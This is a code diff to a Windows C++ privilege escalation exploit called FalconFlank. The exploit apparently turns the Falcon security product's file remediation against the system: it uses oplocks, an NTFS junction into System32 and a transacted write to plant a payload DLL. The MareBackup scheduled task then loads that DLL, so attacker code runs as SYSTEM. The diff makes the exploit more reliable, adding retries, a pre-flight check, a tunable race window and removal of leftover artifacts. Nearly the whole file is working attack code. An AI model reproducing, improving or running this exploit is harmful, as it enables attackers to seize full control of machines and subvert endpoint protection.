@@ -101,18 +101,111 @@ NTSTATUS(NTAPI* _NtSetInformationFile)(
         ))GetProcAddress(GetModuleHandle(L"ntdll.dll"), "NtSetInformationFile");
 
 
-int main()
+// How long to wait (ms) for the payload DLL to connect back to the pipe before
+// giving up. Launching the task and loading the dll normally takes a few
+// seconds, so 60 is a generous default.
+#define PIPE_WAIT_MS 60000
+
+// Best-effort deletion of an NT-native path. The entry is removed once the
+// handle closes (FILE_DELETE_ON_CLOSE). FILE_OPEN_REPARSE_POINT guarantees
+// that for the decoy junction the reparse point itself is deleted instead of
+// anything it points at, so this is safe to use on the decoy tree.
+static void NtDeleteOnClose(const wchar_t* ntPath, bool directory)
 {
+    UNICODE_STRING path = { 0 };
+    RtlInitUnicodeString(&path, ntPath);
+    OBJECT_ATTRIBUTES attr = { 0 };
+    InitializeObjectAttributes(&attr, &path, OBJ_CASE_INSENSITIVE, NULL, NULL);
+    IO_STATUS_BLOCK ios = { 0 };
+    HANDLE h = NULL;
+    ULONG options = FILE_OPEN_REPARSE_POINT | FILE_DELETE_ON_CLOSE |
+        (directory ? FILE_DIRECTORY_FILE : FILE_NON_DIRECTORY_FILE);
+    NTSTATUS st = NtCreateFile(&h, DELETE | SYNCHRONIZE, &attr, &ios, NULL,
+        FILE_ATTRIBUTE_NORMAL, FILE_SHARE_READ | FILE_SHARE_WRITE | FILE_SHARE_DELETE,
+        FILE_OPEN, options, NULL, NULL);
+    if (!st)
+        CloseHandle(h);
+}
 
 
-    HRESULT hr = S_OK;
-    ITaskService* pTaskSvc;
-    hr = CoInitialize(NULL);
+int wmain(int argc, wchar_t* argv[])
+{
+    // Optional command line tuning: pass a custom remediation window in
+    // milliseconds (e.g. FalconFlank.exe 4000) if Falcon needs longer to pick
+    // up the decoy document. The default preserves the original 2 second window.
+    DWORD remediationWaitMs = 2000;
+    if (argc > 1)
+    {
+        DWORD parsed = wcstoul(argv[1], NULL, 10);
+        if (parsed)
+            remediationWaitMs = parsed;
+    }
+
+    if (!_NtSetInformationFile)
+    {
+        printf("[-] Failed to resolve NtSetInformationFile from ntdll.dll.\n");
+        return 1;
+    }
+
+    HRESULT hr = CoInitialize(NULL);
+    if (FAILED(hr))
+    {
+        printf("[-] CoInitialize failed, error : 0x%0.8X\n", hr);
+        return 1;
+    }
     SetPriorityClass(GetCurrentProcess(), HIGH_PRIORITY_CLASS);
     SetThreadPriority(GetCurrentThread(), THREAD_PRIORITY_TIME_CRITICAL);
-    HANDLE hpipe = CreateNamedPipe(L"\\??\\pipe\\FALCONFLANK", PIPE_ACCESS_DUPLEX | FILE_FLAG_FIRST_PIPE_INSTANCE, NULL, 1, NULL, NULL, NULL, NULL);
+
+    HANDLE hpipe = CreateNamedPipe(L"\\??\\pipe\\FALCONFLANK", PIPE_ACCESS_DUPLEX | FILE_FLAG_FIRST_PIPE_INSTANCE | FILE_FLAG_OVERLAPPED, NULL, 1, NULL, NULL, NULL, NULL);
     if (hpipe == INVALID_HANDLE_VALUE)
+    {
+        printf("[-] Failed to create the FALCONFLANK named pipe, error : %d\n", GetLastError());
+        CoUninitialize();
         return 1;
+    }
+
+    // Pre-flight: make sure the trigger task exists before anything is touched
+    // on disk, so unsupported systems fail cleanly with nothing left behind.
+    ITaskService* pTaskSvc = NULL;
+    hr = CoCreateInstance(CLSID_TaskScheduler, NULL, CLSCTX_INPROC_SERVER, IID_ITaskService, (void**)&pTaskSvc);
+    if (FAILED(hr))
+    {
+        printf("[-] Failed to initialize task scheduler COM server, error : 0x%0.8X\n", hr);
+        CloseHandle(hpipe);
+        CoUninitialize();
+        return 1;
+    }
+    hr = pTaskSvc->Connect(_variant_t(), _variant_t(), _variant_t(), _variant_t());
+    if (FAILED(hr))
+    {
+        printf("[-] Failed to connect to task scheduler service, error : 0x%0.8X\n", hr);
+        pTaskSvc->Release();
+        CloseHandle(hpipe);
+        CoUninitialize();
+        return 1;
+    }
+    ITaskFolder* taskfolder = NULL;
+    hr = pTaskSvc->GetFolder((BSTR)L"\\Microsoft\\Windows\\Application Experience", &taskfolder);
+    if (FAILED(hr) || !taskfolder)
+    {
+        printf("[-] Failed to get task scheduler folder, error : 0x%0.8X\n", hr);
+        pTaskSvc->Release();
+        CloseHandle(hpipe);
+        CoUninitialize();
+        return 1;
+    }
+    IRegisteredTask* taskex = NULL;
+    hr = taskfolder->GetTask((BSTR)L"MareBackup", &taskex);
+    if (FAILED(hr) || !taskex)
+    {
+        printf("[-] The \\\\Microsoft\\\\Windows\\\\Application Experience\\\\MareBackup task does not exist on this system, aborting.\n");
+        taskfolder->Release();
+        pTaskSvc->Release();
+        CloseHandle(hpipe);
+        CoUninitialize();
+        return 1;
+    }
+    printf("[*] Pre-flight OK: MareBackup trigger task found, starting the exploit chain.\n");
 
     wchar_t rptarget[] = { L"\\SystemRoot\\System32\\WindowsPowerShell" };
     std::wstring targetPath = rptarget;
@@ -123,7 +216,7 @@ int main()
         (substituteName.size() + 1 + printName.size() + 1) * sizeof(WCHAR));
 
     // Bytes from the start of MountPointReparseBuffer to its PathBuffer field
-    // (i.e. the size of its four USHORT header members) — computed instead
+    // (i.e. the size of its four USHORT header members) - computed instead
     // of hardcoded, in case of future struct changes.
     const USHORT mountPointHeader = static_cast<USHORT>(
         FIELD_OFFSET(REPARSE_DATA_BUFFER, MountPointReparseBuffer.PathBuffer) -
@@ -163,13 +256,14 @@ int main()
 
 
     GUID guid = { 0 };
-    OLECHAR* cch;
+    OLECHAR* cch = NULL;
     CoCreateGuid(&guid);
     StringFromCLSID(guid, &cch);
     IO_STATUS_BLOCK iostat = { 0 };
     wchar_t workdir[MAX_PATH] = { 0 };
     ExpandEnvironmentStrings(L"\\??\\%TEMP%\\Flanker_", workdir, MAX_PATH);
     wcscat(workdir, cch);
+    CoTaskMemFree(cch);
     UNICODE_STRING _workdirpath = { 0 };
     RtlInitUnicodeString(&_workdirpath, workdir);
     OBJECT_ATTRIBUTES objattr = { 0 };
@@ -236,7 +330,7 @@ int main()
     REQUEST_OPLOCK_OUTPUT_BUFFER opout = { 0 };
     opout.StructureLength = sizeof(opout);
     opout.StructureVersion = REQUEST_OPLOCK_CURRENT_VERSION;
-    DWORD cb = NULL;
+    DWORD cb = 0;
     ovoplock.hEvent = CreateEvent(NULL, FALSE, FALSE, NULL);
     if (!DeviceIoControl(hflanker, FSCTL_REQUEST_OPLOCK, &opin, sizeof(opin), &opout, sizeof(opout), &cb, &ovoplock)) {
         if (GetLastError() != ERROR_IO_PENDING) {
@@ -255,99 +349,148 @@ int main()
     WaitForSingleObject(ovoplock.hEvent, INFINITE);
     CloseHandle(hflanker);
 
+    printf("[*] Oplock stage complete, marking the decoy directory and setting the junction...\n");
+
     FILE_DISPOSITION_INFO_EX fdiex = { 0 };
     fdiex.Flags = 0x1 | 0x2;
+    int markAttempts = 0;
     do {
         stat = _NtSetInformationFile(hsys32dir, &iostat, &fdiex, sizeof(fdiex), (FILE_INFORMATION_CLASS)64);
-    } while (stat);
-    CloseHandle(hsys32dir);
-    bool ret = false;
-    while (!DeviceIoControl(hwindir, FSCTL_SET_REPARSE_POINT_EX, buffer.data(), static_cast<DWORD>(totalSize), NULL, NULL, NULL, NULL));
-    Sleep(2000);
-    HANDLE htrans = CreateTransaction(NULL, NULL, NULL, NULL, NULL, NULL, NULL);
-    hflanker = CreateFileTransacted(targetdll, GENERIC_READ | GENERIC_WRITE, ALL_SHARING, NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL,htrans,NULL,NULL);
-    if (!hflanker || hflanker == INVALID_HANDLE_VALUE)
+    } while (stat && ++markAttempts < 100);
+    if (stat)
     {
-        printf("Exploit failed.\n");
-        return 0;
+        printf("[-] Failed to mark the decoy directory for deletion, NTSTATUS : 0x%0.8X\n", stat);
+        return 1;
     }
-    SetEndOfFile(hflanker);
+    CloseHandle(hsys32dir);
+    int reparseAttempts = 0;
+    while (!DeviceIoControl(hwindir, FSCTL_SET_REPARSE_POINT_EX, buffer.data(), static_cast<DWORD>(totalSize), NULL, NULL, NULL, NULL) && ++reparseAttempts < 100);
+    if (reparseAttempts >= 100)
+    {
+        printf("[-] Failed to set the junction reparse point, error : %d\n", GetLastError());
+        return 1;
+    }
+    printf("[*] Junction set - waiting %lu ms for Falcon to remediate the decoy document...\n", remediationWaitMs);
+    Sleep(remediationWaitMs);
+    HANDLE htrans = CreateTransaction(NULL, NULL, NULL, NULL, NULL, NULL, NULL);
+    if (htrans == INVALID_HANDLE_VALUE)
+    {
+        printf("[-] Failed to create the KTM transaction, error : %d\n", GetLastError());
+        return 1;
+    }
+    hflanker = CreateFileTransacted(targetdll, GENERIC_READ | GENERIC_WRITE, ALL_SHARING, NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL,htrans,NULL,NULL);
+    if (hflanker == INVALID_HANDLE_VALUE)
+    {
+        printf("[-] Exploit failed: could not open the target file transacted (the race window was missed), error : %d\n", GetLastError());
+        printf("[*] The decoy tree was left behind and can be removed manually: %ws\n", workdir);
+        CloseHandle(htrans);
+        return 1;
+    }
+    printf("[+] Transacted write window open, writing the payload dll...\n");
+    if (!SetEndOfFile(hflanker))
+        printf("[*] Note: could not truncate the target file (error : %d); the payload will simply overwrite it.\n", GetLastError());
     LARGE_INTEGER li = { 0 };
     li.QuadPart = sizeof(FlankerDll);
     HANDLE hmap = CreateFileMapping(hflanker, NULL, PAGE_READWRITE, li.HighPart, li.LowPart,NULL);
+    if (!hmap)
+    {
+        printf("[-] Failed to create the file mapping, error : %d\n", GetLastError());
+        RollbackTransaction(htrans);
+        CloseHandle(hflanker);
+        CloseHandle(htrans);
+        return 1;
+    }
     void* buff = MapViewOfFile(hmap, FILE_MAP_READ | FILE_MAP_WRITE, NULL, NULL, NULL);
+    if (!buff)
+    {
+        printf("[-] Failed to map the target file, error : %d\n", GetLastError());
+        CloseHandle(hmap);
+        RollbackTransaction(htrans);
+        CloseHandle(hflanker);
+        CloseHandle(htrans);
+        return 1;
+    }
     memmove(buff, FlankerDll, sizeof(FlankerDll));
-    FlushFileBuffers(FlankerDll);
-
-
-    CommitTransaction(htrans);
-    CloseHandle(htrans);
-    CloseHandle(hflanker);
+    if (!FlushFileBuffers(hflanker))
+        printf("[*] Note: FlushFileBuffers failed (error : %d); the transaction commit will still persist the write.\n", GetLastError());
     UnmapViewOfFile(buff);
     CloseHandle(hmap);
-    printf("Exploit succeeded, loading dll, please wait...\n");
 
-    if (SUCCEEDED(hr))
+    if (!CommitTransaction(htrans))
     {
-        hr = CoCreateInstance(CLSID_TaskScheduler,
-            NULL,
-            CLSCTX_INPROC_SERVER,
-            IID_ITaskService,
-            (void**)&pTaskSvc);
-        if (FAILED(hr))
-        {
-            printf("[-] Failed to initialize task scheduler COM server.\n");
-            CoUninitialize();
-            return 1;
-        }
-    }
-    else
-    {
+        printf("[-] Failed to commit the transaction, error : %d\n", GetLastError());
+        CloseHandle(hflanker);
+        CloseHandle(htrans);
         return 1;
     }
-    hr = pTaskSvc->Connect(_variant_t(), _variant_t(), _variant_t(), _variant_t());
-    if (hr)
+    CloseHandle(hflanker);
+    CloseHandle(htrans);
+    printf("[+] Payload committed to the target dll, triggering the MareBackup task...\n");
+
+    // The task objects were validated during pre-flight; just fire the task.
+    IRunningTask* runningtask = NULL;
+    hr = taskex->Run(_variant_t(), &runningtask);
+    if (FAILED(hr))
     {
-        printf("[-] Failed to connect to task scheduler service, error : 0x%0.8X\n", hr);
+        printf("[-] Failed to run the MareBackup scheduled task, error : 0x%0.8X\n", hr);
         return 1;
     }
-    ITaskFolder* taskfolder;
-    pTaskSvc->GetFolder((BSTR)L"\\Microsoft\\Windows\\Application Experience", &taskfolder);
-    if (hr)
-    {
-        printf("[-] Failed to get task scheduler folder, error : 0x%0.8X\n", hr);
-        return 1;
-    }
-    IRegisteredTask* taskex;
-    taskfolder->GetTask((BSTR)L"MareBackup", &taskex);
-    if (hr)
-    {
-        printf("[-] Failed to obtain task object, error : 0x%0.8X\n", hr);
-        return 1;
-    }
-    IRunningTask* runningtask;
-    taskex->Run(_variant_t(), &runningtask);
-    if (hr)
-    {
-        printf("[-] Failed to run scheduled task, error : 0x%0.8X\n", hr);
-        return 1;
-    }
+    printf("[+] MareBackup triggered, waiting up to %d seconds for the payload to signal the pipe...\n", PIPE_WAIT_MS / 1000);
 
 
 
 
-    if (!ConnectNamedPipe(hpipe, NULL))
+    OVERLAPPED ovconn = { 0 };
+    ovconn.hEvent = CreateEvent(NULL, FALSE, FALSE, NULL);
+    bool payloadConnected = false;
+    if (ConnectNamedPipe(hpipe, &ovconn) || GetLastError() == ERROR_PIPE_CONNECTED)
     {
-        printf("[-] ConnectNamedPipe failed, error : %d\n", GetLastError());
+        payloadConnected = true;
+    }
+    else if (GetLastError() == ERROR_IO_PENDING)
+    {
+        if (WaitForSingleObject(ovconn.hEvent, PIPE_WAIT_MS) == WAIT_OBJECT_0)
+            payloadConnected = true;
+    }
+    if (!payloadConnected)
+    {
+        printf("[-] The payload did not connect to the pipe within %d seconds, the dll load most likely failed.\n", PIPE_WAIT_MS / 1000);
+        printf("[*] The payload dll is still in place at: %ws\n", targetdll);
+        printf("[*] Restore or remove it manually, and remove the decoy tree: %ws\n", workdir);
+        CancelIo(hpipe);
+        CloseHandle(ovconn.hEvent);
+        CloseHandle(hpipe);
+        taskex->Release();
+        taskfolder->Release();
+        pTaskSvc->Release();
+        CoUninitialize();
         return 1;
     }
+    CloseHandle(ovconn.hEvent);
+    CloseHandle(hpipe);
+    printf("[+] Payload connected to the pipe, code is now running as SYSTEM.\n");
 
-    
     CloseHandle(hwindir);
     CloseHandle(hworkdir);
     Sleep(1000);
-    DeleteFile(targetdll);
+    if (!DeleteFile(targetdll))
+        printf("[*] The dropped dll is still in use by the payload process; remove it manually once it exits.\n");
 
+    // Best-effort cleanup of the decoy tree so nothing is left behind in the
+    // temp directory. The junction is opened with FILE_OPEN_REPARSE_POINT so
+    // only the reparse point itself is removed, never anything behind it.
+    wchar_t junctionPath[MAX_PATH] = { 0 };
+    wcscpy(junctionPath, workdir);
+    wcscat(junctionPath, L"\\WindowsPowerShell");
+    NtDeleteOnClose(junctionPath, true);
+    NtDeleteOnClose(workdir, true);
 
+    if (runningtask)
+        runningtask->Release();
+    taskex->Release();
+    taskfolder->Release();
+    pTaskSvc->Release();
+    CoUninitialize();
+    printf("[+] Done.\n");
     return 0;
 }
